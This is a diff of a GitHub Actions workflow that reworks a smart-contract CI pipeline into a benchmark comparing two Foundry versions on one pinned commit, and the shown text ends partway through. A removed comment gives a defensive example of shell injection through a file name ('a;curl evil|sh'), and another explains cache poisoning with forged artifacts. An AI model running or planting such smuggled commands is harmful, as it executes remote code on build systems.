@@ -1,24 +1,30 @@
-name: L1 contracts CI
-
+# Temporary workflow for a controlled Foundry comparison on Atlas v34.
+# All measured jobs check out the same source commit. Only the dispatch pin varies.
+name: Atlas v34 CI benchmark
+run-name: Atlas v34 benchmark pair ${{ inputs.pair }} · Foundry ${{ inputs.foundry_version }}
 on:
-  pull_request:
-  push:
-    branches: [main, "draft-*", "draft/**", "release-*", "release/**", "atomic-imt-*"]
   workflow_dispatch:
     inputs:
-      source_sha:
-        description: "Exact commit SHA to regenerate; defaults to the selected ref"
+      foundry_version:
+        description: Upstream Foundry version
+        type: choice
+        required: true
+        options:
+          - v1.8.4
+          - v1.10.1
+      pair:
+        description: Pair label for repeats
         type: string
-        required: false
-
-# Read-only tokens also support baseline recovery for fork PRs.
+        required: true
 permissions:
   contents: read
   actions: read
-
+env:
+  BENCHMARK_SOURCE_SHA: 09cd585b82c3e764f48bbead31917b51280667a6
+  BENCHMARK_BASE_SHA: 5482246f8471a34da013bfdc548d006b49caac00
+  BENCHMARK_FOUNDRY: ${{ inputs.foundry_version }}
+  FOUNDRY_FUZZ_SEED: "0x0000000000000000000000000000000000000000000000000000000000000001"
 jobs:
-  # A retained push baseline avoids repeating the base's coverage in every PR. Missing reports
-  # add a base leg to the same pipeline, including for forks with read-only tokens.
   plan:
     if: github.event.deleted != true
     runs-on: ubuntu-latest
@@ -31,6 +37,10 @@ jobs:
       coverage_command: ${{ steps.plan.outputs.coverage_command }}
     steps:
       - uses: actions/checkout@v4
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+          fetch-depth: 0
       - uses: actions/setup-node@v6
         with:
           node-version-file: .nvmrc
@@ -40,7 +50,27 @@ jobs:
         id: plan
         env:
           GH_TOKEN: ${{ github.token }}
-        run: node .github/scripts/coverage/plan.js
+        run: |-
+          event_file="$(mktemp)"
+          plan_file="$(mktemp)"
+          printf '{"pull_request":{"base":{"sha":"%s"}}}\n' "$BENCHMARK_BASE_SHA" > "$event_file"
+          GITHUB_EVENT_NAME=pull_request GITHUB_EVENT_PATH="$event_file" GITHUB_SHA="$BENCHMARK_SOURCE_SHA" GITHUB_OUTPUT="$plan_file" node .github/scripts/coverage/plan.js
+          node - "$plan_file" <<'JS'
+          const fs = require("node:fs");
+          const plan = fs.readFileSync(process.argv[2], "utf8").trimEnd().split("\n");
+          if (!plan.includes("cached=true")) throw Error("Benchmark needs the same retained coverage baseline in both runs");
+          const updated = plan.map((line) => {
+            const key = line.slice(0, line.indexOf("="));
+            if (key !== "revisions" && key !== "anvil") return line;
+            const data = JSON.parse(line.slice(key.length + 1));
+            for (const revision of data.include ?? data) {
+              if (revision.sha !== process.env.BENCHMARK_SOURCE_SHA) throw Error("Unexpected source revision");
+              revision.foundry_version = process.env.BENCHMARK_FOUNDRY;
+            }
+            return key + "=" + JSON.stringify(data);
+          });
+          fs.appendFileSync(process.env.GITHUB_OUTPUT, updated.join("\n") + "\n");
+          JS
       - name: Make the retained baseline available to this run
         if: steps.plan.outputs.cached == 'true'
         uses: actions/upload-artifact@v4
@@ -49,76 +79,52 @@ jobs:
           name: coverage-base
           path: ${{ runner.temp }}/coverage-base
           if-no-files-found: error
-
   build:
     name: ${{ matrix.kind == 'pr' && 'build' || 'build (base)' }}
-    needs: [plan]
-    strategy: &coverage-strategy
+    needs:
+      - plan
+    strategy:
       fail-fast: false
       matrix:
         include: ${{ fromJSON(needs.plan.outputs.revisions) }}
     runs-on: ubuntu-latest
-
     steps:
-      - &coverage-checkout
-        name: Checkout the repository
+      - name: Checkout the repository
         uses: actions/checkout@v4
         with:
-          ref: ${{ matrix.sha }}
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
           submodules: recursive
-
-      # The revision's own pin rather than the PR's: see `foundryVersion` in the planner.
-      - &coverage-foundry-setup
-        name: Install Foundry
+          persist-credentials: false
+      - name: Install Foundry
         uses: foundry-rs/foundry-toolchain@v1
         with:
           version: ${{ matrix.foundry_version }}
-
-      - &coverage-node-setup
-        name: Use Node.js
+      - name: Use Node.js
         uses: actions/setup-node@v6
         with:
           node-version: ${{ needs.plan.outputs.node_version }}
-          cache: yarn
-
       - name: Install dependencies
         run: yarn
-
-      # Fixture tests for the pruning that decides which restored artifacts are trusted. Every bug
-      # found in it needed a deleted or modified source to show up, so an ordinary run never
-      # exercises it — hence pinning it here, next to the job that relies on it.
       - name: Unit-test the cache pruning
         run: node .github/actions/warm-solc-cache/prune-stale-artifacts.test.js
-
-      - name: Warm solc build cache
-        uses: ./.github/actions/warm-solc-cache
-
       - name: Build da contracts
         working-directory: da-contracts
         run: |
           yarn build:foundry
-
       - name: Build l1 contracts
         working-directory: l1-contracts
         run: |
           yarn build:foundry
-
-      # Reads the cross-commit solc cache, never writes it. A PR's later runs can restore what its
-      # earlier runs saved, so a PR could plant a forged artifact plus a manifest vouching for it and
-      # have check-hashes attest to bytecode that never came from its sources. Constraining the writer
-      # is the only fix: verify-merged-commit.yaml saves artifacts from a clean, cache-disabled build.
-      # A PR pays only its own incremental recompile, since it still warms from the base's cache.
       - name: Create cache
         if: matrix.kind == 'pr'
         uses: actions/cache/save@v4
         with:
-          key: artifacts-l1-ci-${{ github.sha }}
+          key: artifacts-l1-ci-benchmark-${{ github.run_id }}
           path: |
             da-contracts/cache-forge
             da-contracts/out
             l1-contracts/cache-forge
             l1-contracts/out
-
       - name: Upload artifacts for download
         uses: actions/upload-artifact@v4
         with:
@@ -129,143 +135,117 @@ jobs:
             da-contracts/out
             l1-contracts/cache-forge
             l1-contracts/out
-
-  # check-hashes, check-selectors, check-zkstack-out and check-zksync-os-genesis live in
-  # pre-merge-checks.yaml (skipped on draft PRs).
-
   test-foundry:
-    if: github.event_name == 'pull_request'
-    needs: [build, check-verifier-generator-l1]
+    needs:
+      - build
+      - check-verifier-generator-l1
     runs-on: ubuntu-latest
-
     steps:
       - name: Checkout the repository
         uses: actions/checkout@v4
         with:
           submodules: recursive
-
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
       - name: Use Node.js
         uses: actions/setup-node@v6
         with:
           node-version-file: .nvmrc
-          cache: yarn
-
       - name: Install Foundry
-        uses: ./.github/actions/install-foundry
-
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
       - name: Install dependencies
         run: yarn
-
       - name: Restore this commit's artifacts
         uses: ./.github/actions/restore-ci-artifacts
-
+        with:
+          key: artifacts-l1-ci-benchmark-${{ github.run_id }}
       - name: Run tests
         working-directory: ./l1-contracts
         run: yarn test:foundry
-
       - name: Run DA tests
         working-directory: ./da-contracts
         run: yarn test:foundry
-
-      # TODO: restore once we can get back to latest foundry
-      # - name: Check gas snapshots
-      #   working-directory: ./l1-contracts
-      #   run: forge test --match-test MeasureGas --gas-snapshot-check=true
-
   check-verifier-generator-l1:
-    if: github.event_name == 'pull_request'
     runs-on: ubuntu-latest
-
     steps:
       - name: Checkout the repository
         uses: actions/checkout@v4
         with:
           submodules: recursive
-
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
       - name: Install rust
         uses: actions-rs/toolchain@v1
         with:
           toolchain: 1.72.0
-
       - name: Install Rust toolchain
         working-directory: tools/verifier-gen
         run: rustup toolchain install
-
-      # Most of this job was a cold `cargo build --release` of the generator itself.
       - name: Cache cargo build
-        uses: Swatinem/rust-cache@6323deb102c322ba6fcbdcafc7e3dddab59af2b6 # v2.9.2
+        uses: Swatinem/rust-cache@6323deb102c322ba6fcbdcafc7e3dddab59af2b6
         with:
           workspaces: tools/verifier-gen
-
+          save-if: false
       - name: Generate ZKsyncOS verifier
         working-directory: tools/verifier-gen
         run: cargo run --bin zksync_verifier_contract_generator --release -- --variant zksync-os
-
       - name: Compare ZKsyncOSVerifierPlonk.sol
         run: diff tools/verifier-gen/data/ZKsyncOSVerifierPlonk.sol l1-contracts/contracts/state-transition/verifiers/ZKsyncOSVerifierPlonk.sol
-
       - name: Generate ZiSK verifier
         working-directory: tools/verifier-gen
         run: |
           cargo run --bin zksync_verifier_contract_generator --release -- \
             --variant zisk
-
       - name: Compare ZiskVerifier.sol
         run: diff tools/verifier-gen/data/ZiskVerifier.sol l1-contracts/contracts/state-transition/verifiers/ZiskVerifier.sol
-
-  # Foundry coverage and the minimum-coverage gate. Independent of the Anvil interop legs
-  # below, which only add hits on top of this report and are not gated.
   coverage-foundry:
     defaults:
       run:
         working-directory: l1-contracts
     name: ${{ matrix.kind == 'pr' && 'coverage-foundry' || 'coverage-foundry (base)' }}
-    needs: [plan, build]
-    strategy: *coverage-strategy
+    needs:
+      - plan
+      - build
+    strategy:
+      fail-fast: false
+      matrix:
+        include: ${{ fromJSON(needs.plan.outputs.revisions) }}
     runs-on: ubuntu-latest
-
     steps:
-      - *coverage-checkout
-
-      - *coverage-node-setup
-
-      - *coverage-foundry-setup
-
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          submodules: recursive
+          persist-credentials: false
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version: ${{ needs.plan.outputs.node_version }}
+      - name: Install Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ matrix.foundry_version }}
       - name: Install dependencies
         run: yarn
-
       - name: Restore this revision's build artifacts
         uses: actions/download-artifact@v4
         with:
           name: build-artifacts-${{ matrix.kind }}
-
-      # `forge coverage` runs the suite itself, and the `test-foundry` job already gates
-      # on the full (unfiltered) `yarn test:foundry`, so there is no separate test run here.
-      # Apply the same Foundry filters even when the PR changes coverage:foundry.
       - name: Run Foundry coverage
         env:
           COVERAGE_COMMAND: ${{ needs.plan.outputs.coverage_command }}
           FOUNDRY_FUZZ_SEED: "0x0000000000000000000000000000000000000000000000000000000000000001"
         run: bash -c "$COVERAGE_COMMAND --report summary --report lcov"
-
-      # Installing the specific version of `lcov` because of
-      # the `genhtml: ERROR: line ... of ... has branchcov but no linecov data` error.
-      # https://github.com/zgosalvez/github-actions-report-lcov/issues/282
       - name: Install LCOV
-        uses: hrishikesh-kadam/setup-lcov@6c1aa0cc9e1c02f9f58f01ac599f1064ccc83470 # v1.1.0
+        uses: hrishikesh-kadam/setup-lcov@6c1aa0cc9e1c02f9f58f01ac599f1064ccc83470
         with:
           ref: v1.16
-
-      # To ignore coverage for certain directories modify the paths in this step as needed. The
-      # below default ignores coverage results for the test and script directories. Alternatively,
-      # to include coverage in all directories, comment out this step. Note that because this
-      # filtering applies to the lcov file, the summary table generated in the previous step will
-      # still include all files and directories. The `--rc branch_coverage=1` part keeps branch info
-      # in the filtered report, since lcov defaults to removing branch info.
       - name: Filter Foundry coverage directories
         run: |
           lcov --ignore-errors unused --remove lcov.info 'test/*' 'contracts/dev-contracts/*' 'lib/*' '../lib/*' 'lib/' 'deploy-scripts/*' --output-file lcov.info --rc branch_coverage=1
-
       - name: Post Foundry coverage report
         run: |
           {
@@ -275,16 +255,13 @@ jobs:
             lcov --summary lcov.info --rc branch_coverage=1 2>&1
             echo '```'
           } >> "$GITHUB_STEP_SUMMARY"
-
       - name: Verify Foundry minimum coverage
         if: matrix.kind == 'pr'
-        uses: zgosalvez/github-actions-report-lcov@df68834145a4a567247d6a3ea8565c4c39d1fd17 # v4.1.23
+        uses: zgosalvez/github-actions-report-lcov@df68834145a4a567247d6a3ea8565c4c39d1fd17
         with:
           coverage-files: ./l1-contracts/lcov.info
           working-directory: l1-contracts
-          minimum-coverage: 75 # TODO(EVM-944): increase threshold to 85
-
-      # The reporting job rebases Anvil hits onto this file, so it must be the filtered one.
+          minimum-coverage: 75
       - name: Upload Foundry coverage
         uses: actions/upload-artifact@v4
         with:
@@ -292,58 +269,43 @@ jobs:
           name: coverage-foundry-${{ matrix.kind }}
           path: l1-contracts/lcov.info
           if-no-files-found: error
-
-  # A group of specs per runner, sharded in-process within the job. A runner costs the same
-  # whether it uses one core or four, so the parallelism inside a job is free while extra jobs
-  # are not: measured, one spec per runner spent roughly three times the runner minutes to save
-  # well under a minute of wall clock, because each job pays its own fixed setup and the leg cannot
-  # beat its longest single spec.
   coverage-anvil:
-    # Without an explicit name, GitHub builds the job name from every matrix value, so the
-    # spec list would end up in the check name and required-check names would shift whenever
-    # the grouping changed. Name it from the stable group label only.
     name: ${{ matrix.kind == 'pr' && format('coverage-anvil ({0})', matrix.group) || format('coverage-anvil (base, {0})', matrix.group) }}
-    needs: [plan, build]
+    needs:
+      - plan
+      - build
     runs-on: ubuntu-latest
     strategy:
-      # One flaky group should not cancel the others; the reporting job refuses to publish a
-      # partial merge anyway, since it requires every group to report.
       fail-fast: false
       matrix: ${{ fromJSON(needs.plan.outputs.anvil) }}
-
     steps:
-      - *coverage-checkout
-
-      - *coverage-node-setup
-
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          submodules: recursive
+          persist-credentials: false
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version: ${{ needs.plan.outputs.node_version }}
       - name: Install dependencies
         run: yarn
-
       - name: Restore this revision's build artifacts
         uses: actions/download-artifact@v4
         with:
           name: build-artifacts-${{ matrix.kind }}
-
-      - *coverage-foundry-setup
-
+      - name: Install Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ matrix.foundry_version }}
       - name: Install anvil-interop dependencies
         working-directory: l1-contracts/test/anvil-interop
         run: yarn install
-
-      # A multi-spec --spec list still shards in-process, so this group's specs run
-      # concurrently on this runner and their reports are unioned into
-      # coverage/anvil/anvil-lcov.info. Same cap and reasoning as the integration-test job in
-      # anvil-interop-ci.yaml: a worker is 6 Anvil chains plus a hardhat process, so more than
-      # four at once oversubscribes the runner and causes load-dependent RPC flakes. Coverage
-      # mode adds --steps-tracing on top, so if this job starts flaking, lower the cap first.
       - name: Run Anvil interop coverage (${{ matrix.group }})
         working-directory: l1-contracts/test/anvil-interop
         env:
           ANVIL_INTEROP_MAX_PARALLEL_WORKERS: "4"
-          # Via env, not interpolated into the script: `${{ }}` is expanded into the shell *text*
-          # before bash sees it, so a spec file named `a;curl evil|sh.spec.ts` would execute. The
-          # planner also rejects such names, but the boundary is enforced on both sides. Unquoted
-          # below because word-splitting on spaces is exactly what the loop wants.
           SPECS: ${{ matrix.specs }}
         run: |
           args=()
@@ -351,9 +313,6 @@ jobs:
             args+=(--spec "test/anvil-interop/test/hardhat/$spec")
           done
           ANVIL_COVERAGE_MODE=1 yarn ts-node run-coverage.ts "${args[@]}"
-
-      # cleanup.sh is scoped to one port offset, so a cancelled run would otherwise leave the
-      # in-process shard workers' chains behind. Sweep every offset a shard can use.
       - name: Cleanup Anvil
         if: always()
         working-directory: l1-contracts/test/anvil-interop
@@ -361,88 +320,69 @@ jobs:
           for offset in 0 100 200 300 400 500 600 700 800 900; do
             ANVIL_INTEROP_PORT_OFFSET=$offset ANVIL_INTEROP_RUN_SUFFIX="-p$offset" yarn cleanup
           done
-
       - name: Upload group coverage
         uses: actions/upload-artifact@v4
         with:
           overwrite: true
           name: coverage-anvil-${{ matrix.kind }}-${{ matrix.group }}
-          # specs-run.json is what coverage-report checks against the specs on disk.
           path: |
             l1-contracts/coverage/anvil/anvil-lcov.info
             l1-contracts/coverage/anvil/specs-run.json
           if-no-files-found: error
-
-  # Unions the shard reports, merges them onto the Foundry baseline, and publishes the
-  # summaries. Needs neither the build artifacts nor forge — only the LCOV files, node for
-  # the merge scripts, and lcov for filtering and summaries.
   coverage-merge:
     name: ${{ matrix.kind == 'pr' && 'coverage-merge' || 'coverage-merge (base)' }}
-    needs: [plan, coverage-foundry, coverage-anvil]
-    strategy: *coverage-strategy
+    needs:
+      - plan
+      - coverage-foundry
+      - coverage-anvil
+    strategy:
+      fail-fast: false
+      matrix:
+        include: ${{ fromJSON(needs.plan.outputs.revisions) }}
     runs-on: ubuntu-latest
     defaults:
       run:
         working-directory: l1-contracts
-
     steps:
       - name: Checkout the repository
         uses: actions/checkout@v4
         with:
-          ref: ${{ matrix.sha }}
-
-      - *coverage-node-setup
-
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version: ${{ needs.plan.outputs.node_version }}
       - name: Install dependencies
         run: yarn
-
       - name: Install anvil-interop dependencies
         working-directory: l1-contracts/test/anvil-interop
         run: yarn install
-
-      # Guards the union below. Pure string/map logic, no chains involved, runs in seconds.
-      # The merge and the completeness check both live here, so this job runs the harness suites.
       - name: Unit-test the interop harness
         working-directory: l1-contracts/test/anvil-interop
         run: yarn test:unit
-
       - name: Download Foundry coverage
         uses: actions/download-artifact@v4
         with:
           name: coverage-foundry-${{ matrix.kind }}
           path: l1-contracts
-
       - name: Download group coverage
         uses: actions/download-artifact@v4
         with:
           pattern: coverage-anvil-${{ matrix.kind }}-group-*
           path: l1-contracts/coverage/anvil/shards
-
-      # Fails if no group contributed a report, so a broken group cannot pass as
-      # "these specs added no coverage".
       - name: Union group coverage
         working-directory: l1-contracts/test/anvil-interop
         run: yarn merge:shards ../../coverage/anvil/shards
-
-      # Installing the specific version of `lcov` because of
-      # the `genhtml: ERROR: line ... of ... has branchcov but no linecov data` error.
-      # https://github.com/zgosalvez/github-actions-report-lcov/issues/282
       - name: Install LCOV
-        uses: hrishikesh-kadam/setup-lcov@6c1aa0cc9e1c02f9f58f01ac599f1064ccc83470 # v1.1.0
+        uses: hrishikesh-kadam/setup-lcov@6c1aa0cc9e1c02f9f58f01ac599f1064ccc83470
         with:
           ref: v1.16
-
-      # Merge produces two outputs:
-      #   coverage/merged-lcov.info        — Foundry hits + Anvil hits
-      #   coverage/anvil-rebased-lcov.info — Foundry's files/lines/functions, Anvil hits only
-      # Both use Foundry as the baseline so all three reports share the same denominator.
       - name: Merge Foundry + Anvil coverage
         run: yarn coverage:merge
-
       - name: Filter Anvil rebased coverage
         run: |
           lcov --ignore-errors unused --remove coverage/anvil-rebased-lcov.info 'test/*' 'contracts/dev-contracts/*' 'lib/*' '../lib/*' 'lib/' 'deploy-scripts/*' --output-file coverage/anvil-rebased-lcov.info --rc branch_coverage=1
-
       - name: Post Anvil interop coverage report
         run: |
           {
@@ -452,14 +392,11 @@ jobs:
             lcov --summary coverage/anvil-rebased-lcov.info --rc branch_coverage=1 2>&1
             echo '```'
           } >> "$GITHUB_STEP_SUMMARY"
-
       - name: Generate Anvil untested lines report
         run: npx ts-node scripts/generate-untested-lines-report.ts coverage/anvil-rebased-lcov.info coverage/ANVIL_UNTESTED_LINES_REPORT.md
-
       - name: Filter merged coverage
         run: |
           lcov --ignore-errors unused --remove coverage/merged-lcov.info 'test/*' 'contracts/dev-contracts/*' 'lib/*' '../lib/*' 'lib/' 'deploy-scripts/*' --output-file coverage/merged-lcov.info --rc branch_coverage=1
-
       - name: Post merged coverage report
         run: |
           {
@@ -469,15 +406,12 @@ jobs:
             lcov --summary coverage/merged-lcov.info --rc branch_coverage=1 2>&1
             echo '```'
           } >> "$GITHUB_STEP_SUMMARY"
-
       - name: Generate merged untested lines report
         run: npx ts-node scripts/generate-untested-lines-report.ts coverage/merged-lcov.info coverage/MERGED_UNTESTED_LINES_REPORT.md
-
       - name: Verify the measured revision
         env:
           SOURCE_SHA: ${{ matrix.sha }}
         run: test "$(git rev-parse HEAD)" = "$SOURCE_SHA"
-
       - name: Upload coverage artifacts
         if: always() && matrix.kind == 'pr'
         uses: actions/upload-artifact@v4
@@ -494,23 +428,20 @@ jobs:
             l1-contracts/coverage/merged-lcov.info
             l1-contracts/coverage/MERGED_UNTESTED_LINES_REPORT.md
           if-no-files-found: warn
-
-      # PR recovery artifacts stay in this run; only push/dispatch reports become shared baselines.
-      - name: Publish the baseline
-        if: matrix.kind == 'base'
-        uses: actions/upload-artifact@v4
-        with:
-          overwrite: true
-          name: ${{ github.event_name == 'pull_request' && 'coverage-base' || format('coverage-baseline-{0}-{1}', matrix.sha, needs.plan.outputs.recipe) }}
-          path: l1-contracts/coverage/merged-lcov.info
-          if-no-files-found: error
-
   coverage-report:
-    if: always() && github.event_name == 'pull_request'
-    needs: [plan, build, coverage-foundry, coverage-anvil, coverage-merge]
+    if: always()
+    needs:
+      - plan
+      - build
+      - coverage-foundry
+      - coverage-anvil
+      - coverage-merge
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
       - uses: actions/setup-node@v6
         with:
           node-version: ${{ needs.plan.outputs.node_version }}
@@ -532,60 +463,467 @@ jobs:
           COVERAGE_RESULTS: ${{ toJSON(needs) }}
           COVERAGE_INPUTS_READY: ${{ job.status == 'success' }}
           BASE_SHA: ${{ needs.plan.outputs.base_sha }}
-          PR_SHA: ${{ github.sha }}
+          PR_SHA: ${{ env.BENCHMARK_SOURCE_SHA }}
         run: node .github/scripts/coverage/check.js coverage-base/merged-lcov.info coverage-pr/coverage/merged-lcov.info
+  integration-test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          submodules: true
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Install Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Use Node.js
+        uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: Install dependencies
+        run: yarn
+      - name: Build anvil-interop dev artifacts
+        run: yarn l1 build:anvil-interop-dev-artifacts
+      - name: Install anvil-interop dependencies
+        working-directory: l1-contracts/test/anvil-interop
+        run: yarn install
+      - name: TypeScript type check
+        working-directory: l1-contracts/test/anvil-interop
+        run: yarn tsc --noEmit
+      - name: Unit-test the interop harness
+        working-directory: l1-contracts/test/anvil-interop
+        run: yarn test:unit
+      - name: Run interop tests (preloaded state)
+        working-directory: l1-contracts/test/anvil-interop
+        env:
+          ANVIL_INTEROP_MAX_PARALLEL_WORKERS: "4"
+        run: |
+          echo "Running interop tests with preloaded chain states..."
+          yarn ts-node run-hardhat-interop-test.ts
+      - name: Cleanup
+        if: always()
+        working-directory: l1-contracts/test/anvil-interop
+        run: |
+          bash cleanup.sh
+  upgrade-test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          submodules: true
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Install Anvil toolchain (state-compatible with committed states)
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Preserve the pinned Anvil before switching to the build toolchain
+        run: cp "$(command -v anvil)" "$RUNNER_TEMP/anvil-pinned"
+      - name: Install foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Use Node.js
+        uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: Install dependencies
+        run: yarn
+      - name: Build da-contracts artifacts
+        run: yarn da build:foundry
+      - name: Build l1-contracts artifacts
+        run: yarn l1 build:foundry
+      - name: Install anvil-interop dependencies
+        working-directory: l1-contracts/test/anvil-interop
+        run: yarn install
+      - name: Run the latest upgrade test
+        working-directory: l1-contracts/test/anvil-interop
+        env:
+          ANVIL_BIN: ${{ runner.temp }}/anvil-pinned
+        run: |
+          yarn ts-node run-upgrade-test.ts
+      - name: Cleanup
+        if: always()
+        working-directory: l1-contracts/test/anvil-interop
+        run: |
+          bash cleanup.sh
+  foundry-script-build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          submodules: true
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Install Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version-file: .nvmrc
+      - name: Install dependencies
+        run: yarn
+      - name: Build da-contracts artifacts
+        run: yarn da build:foundry
+      - name: Build artifacts
+        run: yarn l1 build:foundry
+      - name: Check deploy-scripts compile
+        working-directory: ./l1-contracts
+        run: forge build deploy-scripts
+      - name: Check solc warnings
+        run: yarn l1 solc-warnings && yarn da solc-warnings
+      - name: Create cache
+        uses: actions/cache/save@v4
+        with:
+          key: artifacts-l1-contracts-foudry-benchmark-${{ github.run_id }}
+          path: |
+            da-contracts/cache-forge
+            da-contracts/out
+            l1-contracts/cache-forge
+            l1-contracts/out
+    env:
+      ANVIL_PRIVATE_KEY: "0xac0974bec39a17e36ba4a6b4d238ff944bacb478cbed5efcae784d7bf4f2ff80"
+      ANVIL_RPC_URL: http://127.0.0.1:8545
+  contract-size:
+    runs-on: ubuntu-latest
+    needs:
+      - foundry-script-build
+    steps:
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          submodules: true
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Install Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version-file: .nvmrc
+      - name: Install dependencies
+        run: yarn
+      - name: Restore l1-contracts artifacts cache
+        uses: actions/cache/restore@v3
+        with:
+          fail-on-cache-miss: true
+          key: artifacts-l1-contracts-foudry-benchmark-${{ github.run_id }}
+          path: |
+            l1-contracts/cache-forge
+            l1-contracts/out
+      - name: Check contract sizes (EIP-170)
+        working-directory: ./l1-contracts
+        run: |
+          # `forge build --sizes` prints a table and exits with error if any contract
+          # exceeds 24,576 bytes. We exclude test/dev/mock contracts and known data-only
+          # contracts that are never deployed standalone. `forge build --sizes` prints
+          # bare contract names when they are unique, so the filter must match by name as
+          # well as by path (dev/test contracts' bare names are shown when unique).
+          forge build --sizes 2>&1 \
+            | grep -E '^\|' \
+            | grep -v 'test/\|Test \|Mock\|dev-contracts/\|Dev \|TestHelper ' \
+            | tee /tmp/sizes.txt
 
-  # FIXME: restore gas report CI
-  # gas-report:
-  #   needs: [build, lint]
-  #   runs-on: ubuntu-latest
+          # Check for any negative runtime margin (= over the limit)
+          if grep -qE '\|\s+-[0-9]' /tmp/sizes.txt; then
+            echo ""
+            echo "❌ The following production contracts exceed the EIP-170 size limit (24,576 bytes):"
+            grep -E '\|\s+-[0-9]' /tmp/sizes.txt
+            exit 1
+          fi
+          echo "✅ All production contracts are within the EIP-170 size limit."
+    env:
+      ANVIL_PRIVATE_KEY: "0xac0974bec39a17e36ba4a6b4d238ff944bacb478cbed5efcae784d7bf4f2ff80"
+      ANVIL_RPC_URL: http://127.0.0.1:8545
+  scripts:
+    runs-on: ubuntu-latest
+    needs:
+      - foundry-script-build
+    timeout-minutes: 30
+    steps:
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          submodules: true
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version-file: .nvmrc
+      - name: Install dependencies
+        run: yarn
+      - name: Restore artifacts cache
+        uses: actions/cache/restore@v3
+        with:
+          fail-on-cache-miss: true
+          key: artifacts-l1-contracts-foudry-benchmark-${{ github.run_id }}
+          path: |
+            da-contracts/cache-forge
+            da-contracts/out
+            l1-contracts/cache-forge
+            l1-contracts/out
+      - name: Use Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Copy configs from template
+        working-directory: ./l1-contracts
+        run: cp -r deploy-script-config-template/. script-config
+      - name: Run anvil
+        run: |
+          anvil > anvil.log 2>&1 &
 
-  #   steps:
-  #     - name: Checkout the repository
-  #       uses: actions/checkout@v4
-  #       with:
-  #         submodules: recursive
+          ANVIL_READY=0
+          for i in {1..10}; do
+            if curl -s -o /dev/null $ANVIL_RPC_URL -X POST -H "Content-Type: application/json" -d '{"jsonrpc":"2.0","method":"eth_chainId","id":1}'; then
+              echo "Anvil is ready"
+              ANVIL_READY=1
+              break
+            else
+              echo "Waiting for Anvil to become ready..."
+              sleep 1
+            fi
+          done
 
-  #     - name: Use Foundry
-  #       uses: ./.github/actions/install-foundry
+          if [ $ANVIL_READY -ne 1 ]; then
+            echo "Anvil failed to become ready after 10 attempts."
+            exit 1
+          fi
+      - name: Run DeployL1CoreContracts script
+        working-directory: ./l1-contracts
+        run: forge script ./deploy-scripts/ecosystem/DeployL1CoreContracts.s.sol --ffi --rpc-url $ANVIL_RPC_URL --broadcast --slow --private-key $ANVIL_PRIVATE_KEY
+      - name: Read bridgehub proxy address
+        id: read-bridgehub
+        working-directory: ./l1-contracts
+        run: |
+          # Extract bridgehub_proxy_addr allowing leading whitespace
+          BRIDGEHUB=$(
+            sed -nE 's/^[[:space:]]*bridgehub_proxy_addr[[:space:]]*=[[:space:]]*"([^"]+)".*/\1/p' \
+              ./script-out/output-deploy-l1.toml | head -n1
+          )
 
-  #     - name: Use Node.js
-  #       uses: actions/setup-node@v6
-  #       with:
-  #         node-version-file: .nvmrc
-  #         cache: yarn
+          echo "Parsed bridgehub_proxy_addr: $BRIDGEHUB"
 
-  #     - name: Install dependencies
-  #       run: yarn
+          if [[ -z "$BRIDGEHUB" || ! "$BRIDGEHUB" =~ ^0x[0-9a-fA-F]{40}$ ]]; then
+            echo "❌ Failed to parse a valid bridgehub address"
+            exit 1
+          fi
 
-  #     - name: Restore artifacts cache
-  #       uses: actions/cache/restore@v4
-  #       with:
